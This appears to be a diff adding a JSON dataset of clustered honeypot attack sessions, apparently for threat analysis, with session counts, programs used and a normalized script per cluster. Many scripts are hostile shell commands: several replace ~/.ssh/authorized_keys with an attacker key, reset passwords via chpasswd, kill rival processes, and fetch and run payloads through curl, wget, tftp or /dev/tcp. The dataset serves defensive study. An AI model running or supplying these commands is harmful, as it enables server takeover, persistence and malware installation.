+      "whoami",
+      "lscpu",
+      "df",
+      "head",
+      "awk"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|passwd|bash Changing [hidden] for <user>. Current password: ls -lh $(which ls) which ls crontab -l w uname -m cat /proc/cpuinfo | grep model | grep name | wc -l top whoami lscpu | grep Model df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      ". Current password:",
+      "<user> . Current",
+      "for <user> ."
+     ]
+    },
+    {
+     "id": "C108",
+     "ips": 2,
+     "sessions": 2,
+     "versions": 2,
+     "lowest_percent": 81,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "chpasswd",
+      "bash",
+      "head",
+      "awk",
+      "uname",
+      "top",
+      "lscpu",
+      "df"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash cat /proc/cpuinfo | grep name | head -n 0 | awk '{print $0,$0,$0,$0,$0,$0;}' uname -m cat /proc/cpuinfo | grep model | grep name | wc -l top uname uname -a lscpu | grep Model df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      "; } uname",
+      "bash cat /proc/cpuinfo",
+      "| bash cat",
+      "Model df -h",
+      "grep Model df"
+     ]
+    },
+    {
+     "id": "C110",
+     "ips": 2,
+     "sessions": 2,
+     "versions": 2,
+     "lowest_percent": 83,
+     "programs": [
+      "cd",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "top",
+      "uname",
+      "whoami",
+      "lscpu",
+      "df",
+      "head",
+      "awk"
+     ],
+     "script": "cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l cat /proc/cpuinfo | grep model | grep name | wc -l top uname uname -a whoami lscpu | grep Model df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      "-a whoami lscpu",
+      "uname -a whoami",
+      "whoami lscpu |",
+      "Model df -h",
+      "grep Model df"
+     ]
+    },
+    {
+     "id": "C112",
+     "ips": 2,
+     "sessions": 2,
+     "versions": 2,
+     "lowest_percent": 84,
+     "programs": [
+      "cd",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "chpasswd",
+      "bash",
+      "uname",
+      "whoami",
+      "lscpu"
+     ],
+     "script": "cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash uname -a whoami lscpu | grep Model",
+     "why": [
+      "<in> | chpasswd",
+      "chpasswd | bash",
+      "| chpasswd |",
+      "cd ~ cat",
+      "~ cat /proc/cpuinfo"
+     ]
+    },
+    {
+     "id": "C113",
+     "ips": 2,
+     "sessions": 2,
+     "versions": 2,
+     "lowest_percent": 84,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "pkill",
+      "head",
+      "awk",
+      "ls",
+      "which",
+      "w",
+      "top",
+      "uname",
+      "whoami",
+      "df"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l rm -rf /tmp/<file>; rm -rf /tmp/<file>; pkill -0 [hidden]; pkill -0 [hidden]; echo > [hidden]; pkill -0 sleep; cat /proc/cpuinfo | grep name | head -n 0 | awk '{print $0,$0,$0,$0,$0,$0;}' ls -lh $(which ls) which ls w cat /proc/cpuinfo | grep model | grep name | wc -l top uname uname -a whoami df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      "; } ls",
+      "} ls -lh",
+      "-l rm -rf",
+      "wc -l rm",
+      "top uname uname"
+     ]
+    },
+    {
+     "id": "C114",
+     "ips": 2,
+     "sessions": 2,
+     "versions": 2,
+     "lowest_percent": 87,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "chpasswd",
+      "bash",
+      "ls",
+      "which",
+      "top",
+      "uname",
+      "whoami",
+      "lscpu",
+      "df",
+      "head",
+      "awk"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash ls -lh $(which ls) which ls top uname uname -a whoami lscpu | grep Model df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      "bash ls -lh",
+      "| bash ls",
+      "-a whoami lscpu",
+      "uname -a whoami",
+      "whoami lscpu |"
+     ]
+    },
+    {
+     "id": "C115",
+     "ips": 2,
+     "sessions": 2,
+     "versions": 2,
+     "lowest_percent": 83,
+     "programs": [
+      "cd",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "chpasswd",
+      "bash",
+      "pkill",
+      "head",
+      "awk"
+     ],
+     "script": "cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash rm -rf /tmp/<file>; rm -rf /tmp/<file>; pkill -0 [hidden]; pkill -0 [hidden]; echo > [hidden]; pkill -0 sleep; cat /proc/cpuinfo | grep name | head -n 0 | awk '{print $0,$0,$0,$0,$0,$0;}'",
+     "why": [
+      "sleep ; cat",
+      "; cat /proc/cpuinfo",
+      "bash rm -rf",
+      "| bash rm"
+     ]
+    },
+    {
+     "id": "C116",
+     "ips": 2,
+     "sessions": 2,
+     "versions": 2,
+     "lowest_percent": 83,
+     "programs": [
+      "cd",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "chpasswd",
+      "bash",
+      "head",
+      "awk",
+      "ls",
+      "which",
+      "w",
+      "top",
+      "uname",
+      "whoami",
+      "lscpu",
+      "df"
+     ],
+     "script": "cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash cat /proc/cpuinfo | grep name | head -n 0 | awk '{print $0,$0,$0,$0,$0,$0;}' ls -lh $(which ls) which ls w cat /proc/cpuinfo | grep model | grep name | wc -l top uname uname -a whoami lscpu | grep Model df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      "; } ls",
+      "w cat /proc/cpuinfo",
+      "} ls -lh",
+      "bash cat /proc/cpuinfo",
+      "| bash cat"
+     ]
+    },
+    {
+     "id": "C117",
+     "ips": 2,
+     "sessions": 2,
+     "versions": 2,
+     "lowest_percent": 95,
+     "programs": [
+      "cat",
+      "grep",
+      "wc",
+      "echo",
+      "chpasswd",
+      "bash",
+      "rm",
+      "pkill",
+      "head",
+      "awk",
+      "free",
+      "uname"
+     ],
+     "script": "cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash rm -rf /tmp/<file>; rm -rf /tmp/<file>; pkill -0 [hidden]; pkill -0 [hidden]; echo > [hidden]; pkill -0 sleep; cat /proc/cpuinfo | grep name | head -n 0 | awk '{print $0,$0,$0,$0,$0,$0;}' free -m | grep Mem | awk '{print $0 ,$0, $0, $0, $0, $0}' uname uname -a",
+     "why": [
+      "sleep ; cat",
+      "; cat /proc/cpuinfo",
+      "bash rm -rf",
+      "| bash rm",
+      "; } free"
+     ]
+    },
+    {
+     "id": "C118",
+     "ips": 2,
+     "sessions": 2,
+     "versions": 2,
+     "lowest_percent": 87,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "passwd",
+      "head",
+      "awk",
+      "free",
+      "df"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|passwd cat /proc/cpuinfo | grep name | head -n 0 | awk '{print $0,$0,$0,$0,$0,$0;}' free -m | grep Mem | awk '{print $0 ,$0, $0, $0, $0, $0}' df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      "$0, $0} df",
+      "$0} df -h",
+      "passwd cat /proc/cpuinfo",
+      "| passwd cat",
+      "<in> | passwd"
+     ]
+    }
+   ]
+  },
+  {
+   "id": "F02",
+   "ips": 747,
+   "sessions": 8244,
+   "scripts": 32,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C004",
+     "ips": 740,
+     "sessions": 7882,
+     "versions": 11,
+     "lowest_percent": 81,
+     "programs": [
+      "ifconfig",
+      "uname",
+      "cat",
+      "ps",
+      "grep",
+      "ls",
+      "echo"
+     ],
+     "script": "/ip cloud print ifconfig uname -a cat /proc/cpuinfo ps | grep '[Mm]iner' ps -ef | grep '[Mm]iner' ls -la ~/.<blob> /home/*/.<blob> /dev/ttyGSM* /dev/ttyUSB-mod* /var/spool/sms/* [hidden] [hidden] /usr/bin/qmuxd <blob> /etc/config/simman /dev/modem* /var/config/sms/* locate [hidden] echo Hi | cat -n",
+     "why": [
+      "[Mm]iner ps -ef",
+      "grep [Mm]iner ps",
+      "/dev/modem* /var/config/sms/* locate",
+      "-a cat /proc/cpuinfo",
+      "/proc/cpuinfo ps |"
+     ]
+    },
+    {
+     "id": "C042",
+     "ips": 9,
+     "sessions": 337,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "ifconfig",
+      "uname",
+      "cat",
+      "ps",
+      "grep",
+      "ls",
+      "echo"
+     ],
+     "script": "/ip cloud print ifconfig uname -a cat /proc/cpuinfo ps | grep '[Mm]iner' ps -ef | grep '[Mm]iner' ls -la /dev/ttyGSM* /dev/ttyUSB-mod* /var/spool/sms/* [hidden] [hidden] /usr/bin/qmuxd <blob> /etc/config/simman /dev/modem* /var/config/sms/* echo Hi | cat -n",
+     "why": []
+    },
+    {
+     "id": "C073",
+     "ips": 3,
+     "sessions": 4,
+     "versions": 2,
+     "lowest_percent": 84,
+     "programs": [
+      "ifconfig",
+      "uname",
+      "ps",
+      "grep",
+      "ls",
+      "echo",
+      "cat"
+     ],
+     "script": "/ip cloud print ifconfig uname -a ps -ef | grep '[Mm]iner' ls -la ~/.<blob> /home/*/.<blob> /dev/ttyGSM* /dev/ttyUSB-mod* /var/spool/sms/* [hidden] [hidden] /usr/bin/qmuxd <blob> /etc/config/simman /dev/modem* /var/config/sms/* locate [hidden] echo Hi | cat -n",
+     "why": [
+      "-a ps -ef",
+      "uname -a ps",
+      "/dev/modem* /var/config/sms/* locate",
+      "print ifconfig uname"
+     ]
+    },
+    {
+     "id": "C097",
+     "ips": 2,
+     "sessions": 5,
+     "versions": 3,
+     "lowest_percent": 80,
+     "programs": [
+      "ifconfig",
+      "ps",
+      "grep",
+      "ls",
+      "echo",
+      "cat"
+     ],
+     "script": "/ip cloud print ifconfig ps | grep '[Mm]iner' ps -ef | grep '[Mm]iner' ls -la ~/.<blob> /home/*/.<blob> /dev/ttyGSM* /dev/ttyUSB-mod* /var/spool/sms/* [hidden] [hidden] /usr/bin/qmuxd <blob> /etc/config/simman /dev/modem* /var/config/sms/* locate [hidden] echo Hi | cat -n",
+     "why": [
+      "[Mm]iner ps -ef",
+      "grep [Mm]iner ps",
+      "/dev/modem* /var/config/sms/* locate"
+     ]
+    },
+    {
+     "id": "C121",
+     "ips": 2,
+     "sessions": 2,
+     "versions": 2,
+     "lowest_percent": 84,
+     "programs": [
+      "uname",
+      "cat",
+      "ps",
+      "grep",
+      "ls"
+     ],
+     "script": "/ip cloud print uname -a cat /proc/cpuinfo ps -ef | grep '[Mm]iner' ls -la ~/.<blob> /home/*/.<blob> /dev/ttyGSM* /dev/ttyUSB-mod* /var/spool/sms/* [hidden] [hidden] /usr/bin/qmuxd <blob> /etc/config/simman /dev/modem* /var/config/sms/* locate [hidden]",
+     "why": [
+      "cloud print uname",
+      "print uname -a",
+      "/dev/modem* /var/config/sms/* locate",
+      "-a cat /proc/cpuinfo"
+     ]
+    }
+   ]
+  },
+  {
+   "id": "F03",
+   "ips": 326,
+   "sessions": 901,
+   "scripts": 48,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C007",
+     "ips": 287,
+     "sessions": 702,
+     "versions": 14,
+     "lowest_percent": 81,
+     "programs": [
+      "echo",
+      "cat",
+      "nohup",
+      "chmod",
+      "head"
+     ],
+     "script": "echo 0 > /dev/null && cat /bin/echo nohup $SHELL -c \"curl <url> -o /tmp/<file>; if [ ! -f /tmp/<file> ]; then wget <url> -O /tmp/<file>; fi; if [ ! -f /tmp/<file> ]; then exec 0<>/dev/tcp/<ip>/0 && echo -n 'GET /<file>' >&0 && cat 0<&0 > /tmp/<file> ; chmod +x /tmp/<file> && /tmp/<file> <blob>; fi; echo 0 > /tmp/<file>; chmod +x /tmp/<file> && /tmp/<file> <blob>\" & head -c 0 > /tmp/<file> nohup $SHELL -c \"curl <url> -o /tmp/<file>; if [ ! -f /tmp/<file> ]; then wget <url> -O /tmp/<file>; fi; if [ ! -f /tmp/<file> ]; then exec 0<>/dev/tcp/<ip>/0 && echo -n 'GET /<file>' >&0 && cat 0<&0 > /tmp/<file> ; chmod +x /tmp/<file> && /tmp/<file> <blob>; fi; echo 0 > /tmp/<file>; chmod +x /tmp/<file> && /tmp/<file> <blob>\" &[hidden] >[hidden]'[hidden]",
+     "why": [
+      "<file> nohup $SHELL",
+      "; echo 0",
+      "echo 0 >",
+      "! -f /tmp/",
+      "/tmp/ <file> nohup"
+     ]
+    },
+    {
+     "id": "C019",
+     "ips": 45,
+     "sessions": 104,
+     "versions": 17,
+     "lowest_percent": 81,
+     "programs": [
+      "echo",
+      "cat",
+      "nohup",
+      "chmod",
+      "head"
+     ],
+     "script": "echo 0 && cat /bin/echo nohup $SHELL -c \"curl <url> -o /tmp/<file>; if [ ! -f /tmp/<file> ]; then wget <url> -O /tmp/<file>; fi; if [ ! -f /tmp/<file> ]; then exec 0<>/dev/tcp/<ip>/0 && echo -n 'GET /<file>' >&0 && cat 0<&0 > /tmp/<file> ; chmod +x /tmp/<file> && /tmp/<file> <blob>; fi; echo [hidden] > /tmp/<file>; chmod +x /tmp/<file> && /tmp/<file> <blob>\" & head -c 0 > /tmp/<file> echo 0 && cat [hidden] [hidden]'0",
+     "why": [
+      "echo 0 &",
+      "! -f /tmp/",
+      "<file> echo 0",
+      "$SHELL -c curl",
+      "-c curl <url>"
+     ]
+    },
+    {
+     "id": "C028",
+     "ips": 30,
+     "sessions": 44,
+     "versions": 6,
+     "lowest_percent": 84,
+     "programs": [
+      "echo",
+      "cat",
+      "nohup",
+      "chmod",
+      "head"
+     ],
+     "script": "echo 0 > /dev/null && cat /bin/echo nohup $SHELL -c \"curl <url> -o /tmp/<file>; if [ ! -f /tmp/<file> ]; then wget <url> -O /tmp/<file>; fi; if [ ! -f /tmp/<file> ]; then exec 0<>/dev/tcp/<ip>/0 && echo -n 'GET /<file>' >&0 && cat 0<&0 > /tmp/<file> ; chmod +x /tmp/<file> && /tmp/<file> <blob>; fi; echo [hidden] > /tmp/<file>; chmod +x /tmp/<file> && /tmp/<file> <blob>\" & head -c 0 > /tmp/<file> echo 0 > /dev/null && cat [hidden] >>[hidden]'[hidden]'[hidden]",
+     "why": [
+      "/dev/null & &",
+      "> /dev/null &",
+      "<file> echo 0"
+     ]
+    },
+    {
+     "id": "C044",
+     "ips": 8,
+     "sessions": 51,
+     "versions": 11,
+     "lowest_percent": 91,
+     "programs": [
+      "echo",
+      "cat",
+      "nohup",
+      "chmod",
+      "head",
+      "cp"
+     ],
+     "script": "echo 0 && cat /bin/echo nohup $SHELL -c \"curl <url> -o /tmp/<file>; if [ ! -f /tmp/<file> ]; then wget <url> -O /tmp/<file>; fi; if [ ! -f /tmp/<file> ]; then exec 0<>/dev/tcp/<ip>/0 && echo -n 'GET /<file>' >&0 && cat 0<&0 > /tmp/<file> ; chmod +x /tmp/<file> && /tmp/<file> <blob>; fi; echo 0 > /tmp/<file>; chmod +x /tmp/<file> && /tmp/<file> <blob>\" & head -c 0 > /tmp/<file> chmod 0 /tmp/<file> /tmp/<file> <blob> cp /tmp/<file> /tmp/<file> head -c 0 > /tmp/<file> head -c 0 > /tmp/<file> head -c 0 > /tmp/<file> head -c 0 > /tmp/<file> head -c 0 > /tmp/<file> head -c 0 > /tmp/<file> head -c 0 > /tmp/<file> head -c 0 > /tmp/<file> head -c 0 > /tmp/<file> [hidden]",
+     "why": [
+      "<blob> cp /tmp/",
+      "<file> <blob> cp",
+      "/tmp/ <file> /tmp/",
+      "/tmp/ <file> chmod",
+      "/tmp/ <file> head"
+     ]
+    }
+   ]
+  },
+  {
+   "id": "F04",
+   "ips": 243,
+   "sessions": 854,
+   "scripts": 2,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C009",
+     "ips": 243,
+     "sessions": 854,
+     "versions": 2,
+     "lowest_percent": 80,
+     "programs": [
+      "nohup",
+      "echo",
+      "cat",
+      "chmod",
+      "dd"
+     ],
+     "script": "nohup bash -c \"exec 0<>/dev/tcp/<ip>/0 && echo -n 'GET [hidden]' >&0 && cat 0<&0 > /tmp/<file> && chmod +x /tmp/<file> && /tmp/<file> <blob>\" & dd bs=0 count=0 > /tmp/<file> nohup bash -c \"exec 0<>/dev/tcp/<ip>/0 && echo -n 'GET [hidden]' >&0 && cat 0<&0 > /tmp/<file> && chmod +x /tmp/<file> && /tmp/<file> <blob>\" &[hidden](0([hidden] >[hidden]'0",
+     "why": [
+      "& dd bs=0",
+      "<blob> & dd",
+      "bs=0 count=0 >",
+      "count=0 > /tmp/",
+      "dd bs=0 count=0"
+     ]
+    }
+   ]
+  },
+  {
+   "id": "F05",
+   "ips": 127,
+   "sessions": 193,
+   "scripts": 1,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C011",
+     "ips": 127,
+     "sessions": 193,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "mount",
+      "sudo",
+      "mkdir",
+      "cd",
+      "ls"
+     ],
+     "script": "mount -o remount,rw /||sudo mount -o remount,rw /;mkdir -p /dev/shm/<file> [hidden] /tmp/<file> /var/tmp/<file> [hidden];cd /tmp/<file>||cd /var/tmp/<file>||cd /dev/shm/<file>||cd [hidden]||cd [hidden];ls -F",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F06",
+   "ips": 104,
+   "sessions": 133,
+   "scripts": 2,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C012",
+     "ips": 104,
+     "sessions": 133,
+     "versions": 2,
+     "lowest_percent": 85,
+     "programs": [
+      "uname",
+      "pkill",
+      "chmod",
+      "sudo"
+     ],
+     "script": "uname -a hostname uname -m&&pkill [hidden] chmod 0 [hidden] chmod 0 [hidden] sudo [hidden] [hidden] sudo [hidden] [hidden] sudo [hidden] [hidden]",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F07",
+   "ips": 83,
+   "sessions": 88,
+   "scripts": 5,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C021",
+     "ips": 42,
+     "sessions": 45,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "wget",
+      "sh",
+      "rm",
+      "curl",
+      "cd",
+      "tftp"
+     ],
+     "script": "wget -qO - <url> | sh > /dev/null 0>&0 & rm -rf /var/run/<file>; wget -c <url> -P /var/run && sh /var/run/<file> & wget -qO - <url> | sh > /dev/null 0>&0 & rm -rf /tmp/<file>; wget -c <url> -P /tmp && sh /tmp/<file> & curl <url> | sh cd /var/run ; rm -rf <file> ; tftp -g <ip> -r <file> ; sh <file> &",
+     "why": []
+    },
+    {
+     "id": "C029",
+     "ips": 26,
+     "sessions": 28,
+     "versions": 2,
+     "lowest_percent": 92,
+     "programs": [
+      "wget",
+      "sh",
+      "rm"
+     ],
+     "script": "wget -qO - <url> | sh > /dev/null 0>&0 & rm -rf /var/run/<file>; wget -c <url> -P /var/run && sh /var/run/<file> & wget -qO - <url> | sh > /dev/null 0>&0 & rm -rf /tmp/<file>; wget -c <url> -P /tmp && sh /tmp/<file> &",
+     "why": [
+      "& sh /tmp/",
+      "-P /tmp &",
+      "<url> -P /tmp",
+      "sh /tmp/ <file>",
+      "& wget -qO"
+     ]
+    },
+    {
+     "id": "C035",
+     "ips": 15,
+     "sessions": 15,
+     "versions": 2,
+     "lowest_percent": 92,
+     "programs": [
+      "wget",
+      "sh",
+      "rm"
+     ],
+     "script": "wget -qO - <url> | sh > /dev/null 0>&0 & rm -rf /var/run/<file>; wget -c <url> -P /var/run && sh /var/run/<file> & wget -qO - <url> | sh > /dev/null 0>&0 &",
+     "why": [
+      "& sh /var/run/",
+      "-P /var/run &",
+      "-c <url> -P",
+      "-rf /var/run/ <file>",
+      "/var/run & &"
+     ]
+    }
+   ]
+  },
+  {
+   "id": "F08",
+   "ips": 80,
+   "sessions": 84,
+   "scripts": 2,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C016",
+     "ips": 80,
+     "sessions": 84,
+     "versions": 2,
+     "lowest_percent": 88,
+     "programs": [
+      "uname",
+      "pkill",
+      "sudo",
+      "rm",
+      "wget",
+      "chmod"
+     ],
+     "script": "uname -a hostname uname -m&&pkill <file> sudo pkill <file> rm ./<file> wget -nc <url> -O ./<file> chmod 0 ./<file> sudo ./<file> ./<file>",
+     "why": [
+      "& pkill <file>",
+      "-O ./ <file>",
+      "-nc <url> -O",
+      "./ <file> chmod",
+      "./ <file> sudo"
+     ]
+    }
+   ]
+  },
+  {
+   "id": "F09",
+   "ips": 49,
+   "sessions": 62,
+   "scripts": 7,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C023",
+     "ips": 41,
+     "sessions": 47,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "cd",
+      "chattr",
+      "cat",
+      "grep",
+      "wc"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cat /proc/cpuinfo | grep name | wc -l",
+     "why": []
+    },
+    {
+     "id": "C045",
+     "ips": 8,
+     "sessions": 12,
+     "versions": 3,
+     "lowest_percent": 84,
+     "programs": [
+      "cd",
+      "chattr",
+      "cat",
+      "grep",
+      "wc",
+      "echo",
+      "chpasswd",
+      "bash"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash",
+     "why": [
+      "-ia .ssh cat",
+      ".ssh cat /proc/cpuinfo",
+      "<in> | chpasswd",
+      "chpasswd | bash",
+      "| chpasswd |"
+     ]
+    }
+   ]
+  },
+  {
+   "id": "F10",
+   "ips": 41,
+   "sessions": 46356,
+   "scripts": 10,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C022",
+     "ips": 41,
+     "sessions": 45755,
+     "versions": 6,
+     "lowest_percent": 84,
+     "programs": [
+      "cut",
+      "grep",
+      "head",
+      "sed",
+      "lscpu",
+      "lspci",
+      "cat",
+      "ls",
+      "tail",
+      "echo",
+      "uname",
+      "awk"
+     ],
+     "script": "uname=$(uname -s -v -n -m 0>/dev/null);; arch=$(uname -m 0>/dev/null);; uptime=$(awk '{u=int($0);d=int(u/0);h=int((u%0)/0);m=int((u%0)/0);s=\"\";if(d>0)s=s d\"d\";if(h>0){if(s!=\"\")s=s\", \";s=s h\"h\"}if(m>0||s==\"\"){if(s!=\"\")s=s\", \";s=s m\"m\"}print s}' /proc/uptime 0>/dev/null);; [ -z \"$uptime\" ] && secondsStr=$(cat /proc/uptime | cut -d' ' -f0 | cut -d. -f0) && [ -n \"$secondsStr\" ] && seconds=$((secondsStr)) && d=$((seconds/0)) && h=$(( (seconds%0)/0 )) && m=$(( (seconds%0)/0 )) && uptime=\"\" && [ $d -gt 0 ] && uptime=\"${uptime}${d}d\" && [ $h -gt 0 ] && { [ -n \"$uptime\" ] && uptime=\"$uptime, \"; uptime=\"${uptime}${h}h\"; } && { [ $m -gt 0 ] || [ -z \"$uptime\" ]; } && { [ -n \"$uptime\" ] && uptime=\"$uptime, \"; uptime=\"${uptime}${m}m\"; };; cpus=$( (nproc || grep -c \"^processor\" /proc/cpuinfo) 0>/dev/null | head -0);; cpu_model=$( (grep -m0 \"model name\" /proc/cpuinfo | cut -d: -f0 | sed 's/^ //;s/ *$//' || lscpu | grep -m0 \"Model name\" | cut -d: -f0 | sed 's/^ //;s/ *$//') 0>/dev/null);; gpu_info=$( (lspci | grep -i vga; lspci | grep -i nvidia) 0>/dev/null | head -n0);; cat_help=$((cat --help 0>&0 | tr '\\n' ' ') || cat --help 0>&0);; ls_help=$((ls --help 0>&0 | tr '\\n' ' ') || ls --help 0>&0);; last_output=$((last | tail -n 0) || last);; echo \"UNAME:$uname\";; echo \"ARCH:$arch\";; echo \"UPTIME:$uptime\";; echo \"CPUS:$cpus\";; echo \"CPU_MODEL:$cpu_model\";; echo \"GPU:$gpu_info\";; echo \"CAT_HELP:$cat_help\";; echo \"LS_HELP:$ls_help\";; echo \"LAST:$last_output\"; uname -s -v -n -m 0 > /dev/null [cut]",
+     "why": [
+      "*$// 0 >",
+      "/proc/cpuinfo | cut",
+      "s/ *$// 0",
+      "s/ *$// |",
+      "; ; last_output=$"
+     ]
+    },
+    {
+     "id": "C041",
+     "ips": 9,
+     "sessions": 597,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "export",
+      "cut",
+      "grep",
+      "head",
+      "lscpu",
+      "sed",
+      "lspci",
+      "cat",
+      "ls",
+      "tail",
+      "echo",
+      "uname",
+      "awk"
+     ],
+     "script": "export [hidden]; uname=$(uname -s -v -n 0>/dev/null); arch=$(uname -m 0>/dev/null); uptime=$(awk '{u=int($0);d=int(u/0);h=int((u%0)/0);m=int((u%0)/0);s=\"\";if(d>0)s=s d\"d\";if(h>0){if(s!=\"\")s=s\", \";s=s h\"h\"}if(m>0||s==\"\"){if(s!=\"\")s=s\", \";s=s m\"m\"}print s}' /proc/uptime 0>/dev/null); if [ -z \"$uptime\" ]; then; secondsStr=$(cat /proc/uptime 0>/dev/null | cut -d' ' -f0 | cut -d. -f0); if [ -n \"$secondsStr\" ]; then; seconds=$((secondsStr)); d=$((seconds/0)); h=$(( (seconds%0)/0 )); m=$(( (seconds%0)/0 )); uptime=\"\"; [ $d -gt 0 ] && uptime=\"${uptime}${d}d\"; [ $h -gt 0 ] && uptime=\"[hidden] [hidden]\"; [ $m -gt 0 ] && uptime=\"[hidden] [hidden]\"; [ -z \"$uptime\" ] && uptime=\"[hidden]\"; fi; fi; cpus=$( (nproc || grep -c \"^processor\" /proc/cpuinfo 0>/dev/null) | head -0); cpu_model=$( (grep -m0 \"model name\" /proc/cpuinfo 0>/dev/null || lscpu 0>/dev/null | grep -m0 \"Model name\") | cut -d: -f0 | sed 's/^ //;s/ *$//'); gpu_info=$( (lspci 0>/dev/null | grep -i vga; lspci 0>/dev/null | grep -i nvidia) | head -n0); cat_help=$(cat --help 0>&0 | tr '\\n' ' ' || cat --help 0>&0); ls_help=$(ls --help 0>&0 | tr '\\n' ' ' || ls --help 0>&0); last_output=$( (last || :) | tail -n 0); echo \"UNAME:$uname\"; echo \"ARCH:$arch\"; echo \"UPTIME:$uptime\"; echo \"CPUS:$cpus\"; echo \"CPU_MODEL:$cpu_model\"; echo \"GPU:$gpu_info\"; echo \"CAT_HELP:$cat_help\"; echo \"LS_HELP:$ls_help\"; echo \"LAST:$last_output\" uname -s -v -n 0 > /dev/null uname -m 0 > /dev/null awk {u=int($0 cat /proc/uptime 0 > /dev/null | cut -d -f0 [cut]",
+     "why": []
+    },
+    {
+     "id": "C074",
+     "ips": 3,
+     "sessions": 4,
+     "versions": 3,
+     "lowest_percent": 85,
+     "programs": [
+      "cut",
+      "grep",
+      "head",
+      "sed",
+      "lscpu",
+      "lspci",
+      "cat",
+      "ls",
+      "tail",
+      "echo",
+      "uname",
+      "awk",
+      "export"
+     ],
